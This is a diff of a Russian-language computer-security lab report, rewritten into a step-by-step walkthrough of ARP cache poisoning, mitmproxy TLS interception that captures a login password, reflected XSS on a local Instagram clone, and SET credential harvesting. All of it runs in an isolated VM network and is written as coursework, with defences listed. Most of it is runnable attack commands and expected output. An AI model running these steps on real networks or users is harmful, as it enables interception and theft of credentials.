@@ -1,76 +1,239 @@
-# 2. Сетевые наблюдения
+# 2. Сетевые наблюдения — воспроизведение руками
 
-## Стенд и границы работы
+Схема (изолированная сеть в Linux-VM, все адреса лабораторные):
 
-Полигон поднят в Linux-VM (Colima, Ubuntu 24.04, aarch64) как изолированная L2-сеть:
-
-| Роль | Адрес | Интерфейс |
+| Роль | IP | Где |
 |---|---|---|
-| Шлюз | `10.10.0.254/24` | bridge `lab2br` |
-| Атакующий | `10.10.0.66/24` | netns `atk`, `v-atk` |
-| Жертва | `10.10.0.10/24` | netns `vic`, `v-vic` |
+| Шлюз | `10.10.0.254` | bridge `lab2br` |
+| Атакующий | `10.10.0.66` | netns `atk` |
+| Жертва | `10.10.0.10` | netns `vic` |
 
-Скрипт стенда: `private/lab02-netns.sh`. Все адреса — RFC1918; реальные пользователи не задействованы. `instagram.com` в задачах — имя, которое `--resolve`/`hosts` направляет на лабораторный сервер-заглушку: реальный сервис не получает ни одного запроса, а перехват трафика в его адрес показывается целиком. Отдельный прогон на настоящем внешнем HTTPS-сервере (`httpbin.org`) подтверждает технику на реальном трафике.
+## Подготовка (однократно)
 
-```mermaid
-flowchart LR
-  V[vic 10.10.0.10] -- "ARP: шлюз = MAC атакующего" --> A[atk 10.10.0.66]
-  A -- "REDIRECT 443→8080" --> M[mitmdump]
-  M -- "upstream TLS" --> G["instagram.com (lab-заглушка, 10.10.0.254:443)"]
-  M --> L[(MITM_POST лог)]
+```sh
+# поднять стенд (bridge + два netns)
+colima ssh -- sudo sh private/lab02-netns.sh
+
+# DNS внутри netns жертвы (резолвер хоста из netns недоступен)
+colima ssh -- sudo mkdir -p /etc/netns/vic
+colima ssh -- sudo sh -c 'echo "nameserver 1.1.1.1" > /etc/netns/vic/resolv.conf'
+
+# выпуск жертвы в интернет (нужен только для 2.2)
+colima ssh -- sudo sh -c '
+iptables -I FORWARD 1 -i lab2br -o eth0 -s 10.10.0.0/24 -j ACCEPT
+iptables -I FORWARD 2 -i eth0 -o lab2br -d 10.10.0.0/24 -m conntrack --ctstate RELATED,ESTABLISHED -j ACCEPT'
 ```
 
-Инструменты: `arpspoof` (dsniff 2.4b1), `tcpdump` 4.99, `mitmproxy` 8.1.1, Playwright Chromium, Social-Engineer Toolkit 8.1.3.
+## Три терминала
+
+```sh
+# T1 — хост (шлюз)
+colima ssh -- sudo -i
+
+# T2 — атакующий
+colima ssh -- sudo ip netns exec atk bash
+
+# T3 — жертва
+colima ssh -- sudo ip netns exec vic bash
+```
+
+Проверка: в T2 `ip -4 addr show v-atk` → `10.10.0.66`; в T3 `ip -4 addr show v-vic` → `10.10.0.10`.
+
+---
 
 ## 2.1 Отравление ARP-кеша
 
-- **Критерий:** MAC шлюза в кеше жертвы стал MAC атакующего, атакующий видит трафик жертвы.
-- **Среда:** netns `atk`/`vic`; `arpspoof`, `tcpdump`.
-- **Наблюдение:** на `vic` — `10.10.0.254 dev v-vic lladdr 92:15:dd:f7:8f:11 REACHABLE` (MAC `v-atk`); в `tcpdump -i v-atk -n icmp` — `IP 10.10.0.10 > 10.10.0.254: ICMP echo request` и `ICMP redirect` от атакующего.
-- **Вывод:** ARP не аутентифицирован; поддельный unicast-reply перезаписывает кеш жертвы. `net.ipv4.ip_forward=1` превращает отравление в MITM (иначе трафик теряется). `send_redirects=0` на атакующем отключает подсказки жертве вернуться к прямому маршруту.
-- **Пробел:** полигон виртуальный; в реальной сети нужен доступ к общему L2-сегменту.
+**T2:**
 
-Команда: `colima ssh -- sudo sh private/lab02-2.1.sh`.
+```sh
+sysctl -w net.ipv4.ip_forward=1
+arpspoof -i v-atk -t 10.10.0.10 10.10.0.254 &
+arpspoof -i v-atk -t 10.10.0.254 10.10.0.10 &
+tcpdump -i v-atk -n icmp
+```
 
-## 2.2 Перехват TLS: `mitmproxy` + `arpspoof`, пароль в открытом виде
+**T3:** пакет жертвы создаёт ARP-запрос, атакующий отвечает подделкой:
 
-- **Критерий:** жертва открывает `instagram.com` и отправляет форму логина; атакующий видит расшифрованный POST с паролем.
-- **Среда:** бот (curl) на `vic`; `--resolve instagram.com:443:10.10.0.254` направляет имя на lab-заглушку; на `atk` — ARP-спуф + `iptables REDIRECT 443→8080` + `mitmdump --mode transparent`.
-- **Наблюдение (полная цепочка доказательств):**
-  1. Кеш жертвы отравлен: `10.10.0.254 dev v-vic lladdr 92:15:dd:f7:8f:11 REACHABLE`.
-  2. Сертификат, который фактически получает жертва (`openssl s_client -servername instagram.com`):
-     `issuer=CN = mitmproxy, O = mitmproxy; subject=CN = instagram.com` — прямое доказательство подмены сертификата.
-  3. Бот открыл страницу и отправил форму: `GET / -> 200`, `POST /login -> 200`, при этом проверка сертификата не отключалась: клиент доверяет CA mitmproxy (`curl --cacert .../mitmproxy-ca-cert.pem`), а не `-k`.
-  4. Расшифрованный POST на атакующем:
-     `MITM_POST 2026-12-04T15:05:58 https://instagram.com/login username=bot&password=SuperSecret123`.
-- **Вывод:** ARP-спуф заводит трафик в `atk`; REDIRECT передаёт соединение в `mitmdump`; тот терминирует TLS, предъявляя жертве сертификат `instagram.com`, подписанный CA mitmproxy, и подключается к серверу отдельно. Клиент, доверяющий этому CA, видит «валидную» цепочку — поэтому пароль читается в открытом виде.
-- **Пробел / граница:** оригинальный приватный ключ Instagram не используется и не нужен — подменяется цепочка доверия. Реальный браузер без доверия CA mitmproxy покажет ошибку, мобильное приложение дополнительно защищено pinning. Именно поэтому стендная «инста» — локальная заглушка: запросы к чужому реальному сервису не отправляются.
+```sh
+ping -c 3 10.10.0.254
+ip neigh show 10.10.0.254
+```
 
-### Подтверждение на настоящем внешнем сервере
+Ожидаемо: `lladdr 92:15:dd:f7:8f:11` (это MAC `v-atk` из T2: `ip link show v-atk`). В T2 tcpdump видит `IP 10.10.0.10 > 10.10.0.254: ICMP echo request` — трафик жертвы проходит через атакующего.
 
-`private/lab02-2.2-real.sh` повторяет атаку к реальному HTTPS-серверу `httpbin.org` (интернет через NAT стенда): бот отправляет тестовые креды, атакующий видит
-`MITM_POST ... https://httpbin.org/post username=bot&password=SuperSecret123`, upstream-соединение mitmproxy — `server connect 3.221.253.123:443`. Техника идентична; разница только в имени/IP цели.
+Смысл: ARP не аутентифицирован; `ip_forward` превращает подмену в MITM. Защита: DAI, DHCP snooping, port security.
 
-## 2.3 XSS на странице `instagram.com`
+Стоп: `pkill arpspoof` в T2.
 
-- **Критерий:** payload `<script>alert(1)</script>` выполняется в браузере.
-- **Среда:** lab-страница `/profile?bio=...`, Playwright Chromium.
-- **Наблюдение:** URL `https://instagram.com/profile?bio=%3Cscript%3Ealert%281%29%3C/script%3E`, вывод `DIALOGS ['1']`, `BODY Instagram clone`.
-- **Вывод:** параметр `bio` вставляется в HTML без экранирования (reflected XSS); браузер исполняет данные как код. `alert` — безопасное доказательство; реальный payload мог бы украсть сессию или подменить форму логина.
-- **Пробел:** вектор доставки (ссылка) заменён прямым переходом.
+---
 
-Команда: `colima ssh -- sudo sh private/lab02-2.3.sh`.
+## 2.2 mitmproxy + arpspoof: подмена сертификата, пароль открытым текстом
 
-## 2.4 Фишинг через SET
+Жертва ходит на **реальный сайт** `httpbin.org` (публичный тестовый полигон). Хост ничего не хостит — только роутер. Сертификат жертве подменяет сам mitmproxy на лету.
 
-- **Критерий:** SET клонирует страницу входа и получает введённые креды.
-- **Среда:** SET 8.1.3 в netns `atk` (POST-back `10.10.0.66`), локальная страница-источник на `10.10.0.254:8080`, жертва на `vic`.
-- **Наблюдение:** `Credential Harvester is running on port 80`; жертва: `GET 200`, POST формы; в `/opt/set/src/logs/harvester.log` — `username=victim`, `password=Hunter2!`.
-- **Вывод:** Site Cloner копирует HTML и переписывает `action` формы на хост атакующего; жертва отправляет пароль на чужой сервер, не проверив адрес.
-- **Пробел:** страница-источник — локальная; в реальной атаке нужен убедительный домен и HTTPS, а защита — phishing-resistant MFA.
+**T2 — отравление ARP:**
 
-Команда: `colima ssh -- sudo sh private/lab02-2.4.sh`.
+```sh
+sysctl -w net.ipv4.ip_forward=1
+sysctl -w net.ipv4.conf.all.send_redirects=0
+arpspoof -i v-atk -t 10.10.0.10 10.10.0.254 &
+arpspoof -i v-atk -t 10.10.0.254 10.10.0.10 &
+```
 
-## Общий вывод
+**T3 — толчок и проверка кеша** (подождать ~5 секунд, пока arpspoof перезапишет запись):
 
-Общая причина всех четырёх пунктов — доверие к неаутентифицированным или подменяемым механизмам: ARP, цепочке сертификатов, выводу без экранирования, внешнему виду страницы. Защита слоями: DAI/port security; контроль доверенных CA и pinning; кодирование вывода и CSP; WebAuthn, обучение, проверка домена.
+```sh
+ping -c 2 10.10.0.254
+sleep 5
+ip neigh show 10.10.0.254     # lladdr = MAC атакующего
+```
+
+**T2 — заворачиваем весь HTTPS в mitmproxy:**
+
+```sh
+iptables -t nat -A PREROUTING -i v-atk -p tcp --dport 443 -j REDIRECT --to-port 8080
+mitmdump --mode transparent --listen-port 8080 --ssl-insecure \
+  -s /Users/nikitamorozov/Dev/computer_security/private/lab02-mitm.py \
+  -w /tmp/lab2.flows
+```
+
+**T3 — жертва смотрит сертификат и логинится на реальном сайте:**
+
+```sh
+# какой сертификат реально пришёл
+openssl s_client -connect httpbin.org:443 -servername httpbin.org </dev/null 2>/dev/null \
+  | openssl x509 -noout -issuer -subject
+
+# GET страницы + POST формы (проверка цепочки НЕ отключена: --cacert вместо -k)
+curl --cacert /root/.mitmproxy/mitmproxy-ca-cert.pem -sS -o /dev/null \
+  -w 'GET  -> %{http_code}\n' https://httpbin.org/
+curl --cacert /root/.mitmproxy/mitmproxy-ca-cert.pem -sS \
+  -d 'username=bot&password=SuperSecret123' -o /dev/null \
+  -w 'POST -> %{http_code}\n' https://httpbin.org/post
+```
+
+Ожидаемо:
+- `issuer=CN = mitmproxy, O = mitmproxy`, `subject=CN = httpbin...` — сертификат подменён: mitmproxy сгенерировал его на лету и подписал своим CA;
+- `GET -> 200`, `POST -> 200` — клиент принял подмену, потому что доверяет CA mitmproxy;
+- на экране T2 mitmdump печатает:
+
+```text
+MITM_POST ... https://httpbin.org/post username=bot&password=SuperSecret123
+```
+
+Пароль виден открытым текстом. Проверка не ослаблена (`-k` не используется): это модель корпоративного TLS-inspection. Оригинальный ключ сайта не нужен — подменяется цепочка доверия.
+
+Стоп (T2): `Ctrl-C`, затем:
+
+```sh
+iptables -t nat -D PREROUTING -i v-atk -p tcp --dport 443 -j REDIRECT --to-port 8080
+pkill arpspoof
+```
+
+---
+
+## 2.3 XSS на странице instagram.com (локальная копия)
+
+XSS на реальном Instagram проводить нельзя, поэтому страница-копия с уязвимым параметром `bio` поднимается у нас (только для этого пункта).
+
+**T1:**
+
+```sh
+mkdir -p /tmp/lab2site
+openssl req -x509 -newkey rsa:2048 -nodes \
+  -keyout /tmp/lab2site/key.pem -out /tmp/lab2site/cert.pem -days 1 \
+  -subj "/CN=instagram.com" \
+  -addext "subjectAltName=DNS:instagram.com,DNS:www.instagram.com,IP:10.10.0.254"
+echo "10.10.0.254 instagram.com" >> /etc/hosts
+
+python3 /Users/nikitamorozov/Dev/computer_security/private/lab02-site.py
+```
+
+**T1, вторым запуском (браузер):**
+
+```sh
+PLAYWRIGHT_BROWSERS_PATH=/home/nikitamorozov.guest/.cache/ms-playwright \
+  /tmp/pw/bin/python /Users/nikitamorozov/Dev/computer_security/private/lab02-2.3.py
+```
+
+Ожидаемо:
+
+```text
+URL https://instagram.com/profile?bio=%3Cscript%3Ealert%281%29%3C/script%3E
+DIALOGS ['1']
+```
+
+Chromium выполнил `<script>alert(1)</script>`: параметр `bio` отражается в HTML без экранирования. Защита: кодирование вывода, CSP, `HttpOnly`.
+
+Уборка (T1): `pkill -f lab02-site.py`; `sed -i '\|10.10.0.254 instagram.com|d' /etc/hosts`.
+
+---
+
+## 2.4 setoolkit: фишинг с клонированием страницы
+
+**T1 — страница-источник, которую SET будет клонировать:**
+
+```sh
+python3 /Users/nikitamorozov/Dev/computer_security/private/lab02-phish-clone.py
+```
+
+**T2 — SET:**
+
+```sh
+cd /opt/set
+/tmp/set-venv/bin/python setoolkit
+```
+
+Меню (по порядку):
+
+```text
+1  Social-Engineering Attacks
+2  Website Attack Vectors
+3  Credential Harvester Attack Method
+2  Site Cloner
+IP address for the POST back: 10.10.0.66
+Enter the url to clone:       http://10.10.0.254:8080/
+```
+
+Дождаться: `Credential Harvester is running on port 80`.
+
+**T3 — жертва открывает клон и вводит логин/пароль:**
+
+```sh
+curl -sS -o /dev/null -w 'GET  -> %{http_code}\n' http://10.10.0.66/
+curl -sS --http0.9 -o /dev/null -w 'POST -> %{http_code}\n' \
+  -d 'username=victim&password=Hunter2!' http://10.10.0.66/
+```
+
+**T2:** `Ctrl-C` (выйти из SET), затем:
+
+```sh
+cat /opt/set/src/logs/harvester.log
+```
+
+Ожидаемо:
+
+```text
+username=victim
+password=Hunter2!
+```
+
+SET клонировал страницу и переписал `action` формы на хост атакующего — жертва отправила пароль ему. Защита: WebAuthn/passkeys, менеджер паролей, обучение.
+
+---
+
+## Уборка после лабы
+
+```sh
+# T2
+pkill arpspoof; pkill mitmdump; pkill -f setoolkit
+iptables -t nat -D PREROUTING -i v-atk -p tcp --dport 443 -j REDIRECT --to-port 8080 2>/dev/null
+
+# T1
+pkill -f lab02-site.py; pkill -f lab02-phish-clone.py
+
+# T3
+ip neigh del 10.10.0.254 dev v-vic 2>/dev/null
+```
+
+Полная очистка стенда: `colima ssh -- sudo sh -c 'ip netns del atk; ip netns del vic; ip link del lab2br'`.
